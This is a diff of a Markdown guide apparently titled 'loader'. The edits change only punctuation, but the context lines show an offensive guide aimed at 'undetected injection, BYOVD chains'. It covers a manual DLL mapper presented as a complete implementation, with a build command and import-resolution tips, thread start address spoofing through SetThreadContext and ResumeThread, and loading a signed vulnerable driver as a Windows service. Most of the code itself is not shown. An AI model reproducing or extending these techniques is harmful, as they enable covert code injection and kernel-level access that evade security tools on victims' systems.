@@ -2,7 +2,7 @@
 <!-- unlocks: undetected injection, BYOVD chains -->
 # loader
 
-## Manual mapper — complete minimal implementation
+## Manual mapper  -  complete minimal implementation
 
 ```cpp
 #include <Windows.h>
@@ -104,7 +104,7 @@ bool manual_map(HANDLE hProc, const char* dllPath) {
 }
 ```
 
-Build: `cl /std:c++20 /O2 mapper.cpp`. First failure point: imports non résolus — complete the stub, or resolve externally by walking `_IMAGE_IMPORT_DESCRIPTOR` + `GetModuleHandle` on the target's loaded modules.
+Build: `cl /std:c++20 /O2 mapper.cpp`. First failure point: imports non résolus  -  complete the stub, or resolve externally by walking `_IMAGE_IMPORT_DESCRIPTOR` + `GetModuleHandle` on the target's loaded modules.
 
 ## Thread start address spoofing
 
@@ -125,7 +125,7 @@ SetThreadContext(th, &ctx);
 ResumeThread(th);
 ```
 
-## BYOVD — vulnerable driver load
+## BYOVD  -  vulnerable driver load
 
 ```cpp
 // Install a known-signed vulnerable driver as a Windows service, start it.
